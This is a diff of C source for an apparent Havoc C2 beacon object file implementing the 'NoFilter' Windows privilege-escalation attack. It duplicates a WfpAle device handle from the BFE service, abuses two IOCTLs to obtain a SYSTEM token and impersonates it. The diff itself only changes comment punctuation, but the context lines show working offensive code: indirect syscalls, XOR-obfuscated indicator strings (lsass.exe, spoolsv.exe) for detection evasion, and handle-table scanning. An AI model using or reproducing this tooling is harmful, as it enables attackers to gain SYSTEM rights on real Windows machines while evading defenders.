@@ -30,8 +30,8 @@
  *
  * Technique: deepinstinct/NoFilter Attack #1 (DEF CON 31)
  *   1. Duplicate WfpAle device handle from BFE service
- *   2. IOCTL 0x128000 — kernel-mode token insertion into WFP hash table
- *   3. IOCTL 0x124008 — retrieve SYSTEM token from hash table
+ *   2. IOCTL 0x128000 -- kernel-mode token insertion into WFP hash table
+ *   3. IOCTL 0x124008 -- retrieve SYSTEM token from hash table
  *   4. Impersonate the SYSTEM token on current thread
  *
  * OPSEC features:
@@ -60,7 +60,7 @@
  * DFR declarations
  * ================================================================ */
 
-/* NTDLL — auto indirect syscall via Havoc NtApi[] table */
+/* NTDLL -- auto indirect syscall via Havoc NtApi[] table */
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtQuerySystemInformation(ULONG, PVOID, ULONG, PULONG);
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtOpenProcess(PHANDLE, ACCESS_MASK, PVOID, PVOID);
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtDuplicateObject(HANDLE, HANDLE, HANDLE, PHANDLE, ACCESS_MASK, ULONG, ULONG);
@@ -69,11 +69,11 @@ DECLSPEC_IMPORT LONG WINAPI NTDLL$NtQueryObject(HANDLE, ULONG, PVOID, ULONG, PUL
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtSetInformationThread(HANDLE, ULONG, PVOID, ULONG);
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtClose(HANDLE);
 
-/* NTDLL — NOT in NtApi[] table, normal ntdll call */
+/* NTDLL -- NOT in NtApi[] table, normal ntdll call */
 DECLSPEC_IMPORT LONG WINAPI NTDLL$NtDeviceIoControlFile(HANDLE, HANDLE, PVOID, PVOID, PVOID, ULONG, PVOID, ULONG, PVOID, ULONG);
 DECLSPEC_IMPORT LONG WINAPI NTDLL$RtlAdjustPrivilege(ULONG, UCHAR, UCHAR, PUCHAR);
 
-/* ADVAPI32 — SCM for BFE PID discovery */
+/* ADVAPI32 -- SCM for BFE PID discovery */
 DECLSPEC_IMPORT SC_HANDLE WINAPI ADVAPI32$OpenSCManagerW(LPCWSTR, LPCWSTR, DWORD);
 DECLSPEC_IMPORT SC_HANDLE WINAPI ADVAPI32$OpenServiceW(SC_HANDLE, LPCWSTR, DWORD);
 DECLSPEC_IMPORT BOOL WINAPI ADVAPI32$QueryServiceStatusEx(SC_HANDLE, SC_STATUS_TYPE, LPBYTE, DWORD, LPDWORD);
@@ -191,14 +191,14 @@ typedef struct {
     ULONG             Reserved[22];
 } OBJECT_TYPE_INFO;
 
-/* IOCTL structures — natural alignment (no packing) */
+/* IOCTL structures -- natural alignment (no packing) */
 typedef struct { ULONG_PTR ProcessId; ULONG_PTR TokenHandle; } IOCTL_REF_IN;
 typedef struct { LUID TokenLuid; } IOCTL_REF_OUT;
 typedef struct { LUID TokenLuid; } IOCTL_QRY_IN;
 typedef struct { ULONG_PTR TokenHandle; } IOCTL_QRY_OUT;
 
 /* ================================================================
- * Global state — forced to .data (no .bss)
+ * Global state -- forced to .data (no .bss)
  * ================================================================ */
 
 #define OUT_BUF_SIZE 8192
@@ -214,7 +214,7 @@ __attribute__((section(".data"))) static volatile int g_init = 1;
 #define ZERO_G_INIT() do { int _z = 0; g_init = _z; (void)_z; } while(0)
 
 /* ================================================================
- * Output buffer — single BeaconOutput call
+ * Output buffer -- single BeaconOutput call
  * ================================================================ */
 
 static void out_init(void) {
@@ -246,7 +246,7 @@ static void out_flush(void) {
 }
 
 /* ================================================================
- * XOR string decode — stack-only, scrubbed after use
+ * XOR string decode -- stack-only, scrubbed after use
  * ================================================================ */
 
 static void xdecw(wchar_t *dst, const unsigned char *enc, int byte_len) {
@@ -259,13 +259,13 @@ static void xdecw(wchar_t *dst, const unsigned char *enc, int byte_len) {
 }
 
 /* ================================================================
- * Encoded strings — all IOC strings XOR'd with 0x37
+ * Encoded strings -- all IOC strings XOR'd with 0x37
  *
  * Generated & verified:
  *   python3 -c "XK=0x37; [print(f'0x{ord(c)^XK:02X},0x{0^XK:02X}') for c in s]"
  * ================================================================ */
 
-/* L"\Device\WfpAle" — \=0x5C^37=6B  D=73  e=52  v=41  i=5E  c=54  e=52
+/* L"\Device\WfpAle" -- \=0x5C^37=6B  D=73  e=52  v=41  i=5E  c=54  e=52
  *                      \=6B  W=60  f=51  p=47  A=76  l=5B  e=52 */
 static const unsigned char g_enc_devname[] = {
     0x6B,0x37, 0x73,0x37, 0x52,0x37, 0x41,0x37, 0x5E,0x37, 0x54,0x37,
@@ -274,26 +274,26 @@ static const unsigned char g_enc_devname[] = {
 };
 #define ENC_DEVNAME_BYTES 28
 
-/* L"BFE" — B=75 F=71 E=72 */
+/* L"BFE" -- B=75 F=71 E=72 */
 static const unsigned char g_enc_bfe[] = { 0x75,0x37, 0x71,0x37, 0x72,0x37 };
 #define ENC_BFE_BYTES 6
 
-/* L"File" — F=71 i=5E l=5B e=52 (for type-safe NtQueryObject filtering) */
+/* L"File" -- F=71 i=5E l=5B e=52 (for type-safe NtQueryObject filtering) */
 static const unsigned char g_enc_file[] = { 0x71,0x37, 0x5E,0x37, 0x5B,0x37, 0x52,0x37 };
 #define ENC_FILE_BYTES 8
 
-/* L"Token" — T=63 o=58 k=5C e=52 n=59 */
+/* L"Token" -- T=63 o=58 k=5C e=52 n=59 */
 static const unsigned char g_enc_tkn[] = { 0x63,0x37, 0x58,0x37, 0x5C,0x37, 0x52,0x37, 0x59,0x37 };
 #define ENC_TKN_BYTES 10
 
-/* L"lsass.exe" — l=5B s=44 a=56 s=44 s=44 .=19 e=52 x=4F e=52 */
+/* L"lsass.exe" -- l=5B s=44 a=56 s=44 s=44 .=19 e=52 x=4F e=52 */
 static const unsigned char g_enc_lsa[] = {
     0x5B,0x37, 0x44,0x37, 0x56,0x37, 0x44,0x37,
     0x44,0x37, 0x19,0x37, 0x52,0x37, 0x4F,0x37, 0x52,0x37
 };
 #define ENC_LSA_BYTES 18
 
-/* L"services.exe" — s=44 e=52 r=45 v=41 i=5E c=54 e=52 s=44 .=19 e=52 x=4F e=52 */
+/* L"services.exe" -- s=44 e=52 r=45 v=41 i=5E c=54 e=52 s=44 .=19 e=52 x=4F e=52 */
 static const unsigned char g_enc_svc[] = {
     0x44,0x37, 0x52,0x37, 0x45,0x37, 0x41,0x37,
     0x5E,0x37, 0x54,0x37, 0x52,0x37, 0x44,0x37,
@@ -301,7 +301,7 @@ static const unsigned char g_enc_svc[] = {
 };
 #define ENC_SVC_BYTES 24
 
-/* L"spoolsv.exe" — s=44 p=47 o=58 o=58 l=5B s=44 v=41 .=19 e=52 x=4F e=52 */
+/* L"spoolsv.exe" -- s=44 p=47 o=58 o=58 l=5B s=44 v=41 .=19 e=52 x=4F e=52 */
 static const unsigned char g_enc_spoolsv[] = {
     0x44,0x37, 0x47,0x37, 0x58,0x37, 0x58,0x37,
     0x5B,0x37, 0x44,0x37, 0x41,0x37, 0x19,0x37,
@@ -362,7 +362,7 @@ static HANDLE open_proc(DWORD pid, ACCESS_MASK access) {
 }
 
 /* ================================================================
- * check_type — ObjectTypeInformation query (SAFE, never deadlocks)
+ * check_type -- ObjectTypeInformation query (SAFE, never deadlocks)
  *
  * NtQueryObject(ObjectTypeInformation) never blocks, unlike
  * ObjectNameInformation which can deadlock on named pipes / ALPC.
@@ -381,7 +381,7 @@ static BOOL check_type(HANDLE dup, const wchar_t *expected) {
 }
 
 /* ================================================================
- * find_handles — scan system handle table
+ * find_handles -- scan system handle table
  *
  * FIX #3: Uses ObjectTypeInformation (never deadlocks) to filter
  * handles BEFORE calling ObjectNameInformation. Only queries name
@@ -439,7 +439,7 @@ static LONG find_handles(
                 cur_proc, &dup, 0, 0, MY_DUPLICATE_SAME_ACCESS);
             if (ds != STATUS_SUCCESS || !dup) continue;
 
-            /* Type check FIRST — safe, never deadlocks */
+            /* Type check FIRST -- safe, never deadlocks */
             if (file_type_idx == 0) {
                 if (check_type(dup, file_type))
                     file_type_idx = he->ObjectTypeIndex;
@@ -639,7 +639,7 @@ void go(char *args, int alen)
                (unsigned long long)tok_val, (unsigned)tok_type);
     NTDLL$NtClose(sys_proc); sys_proc = NULL;
 
-    /* Phase 5: IOCTL — insert token into kernel hash table */
+    /* Phase 5: IOCTL -- insert token into kernel hash table */
     LUID token_luid;
     MSVCRT$memset(&token_luid, 0, sizeof(token_luid));
     st = ioc_ref(ale_handle, target_pid, tok_val, &token_luid);
@@ -650,7 +650,7 @@ void go(char *args, int alen)
     out_printf("[+] S7:%08lx:%08lx\n",
                token_luid.HighPart, token_luid.LowPart);
 
-    /* Phase 6: IOCTL — retrieve SYSTEM token */
+    /* Phase 6: IOCTL -- retrieve SYSTEM token */
     HANDLE raw_token = NULL;
     st = ioc_qry(ale_handle, &token_luid, &raw_token);
     NTDLL$NtClose(ale_handle); ale_handle = NULL;
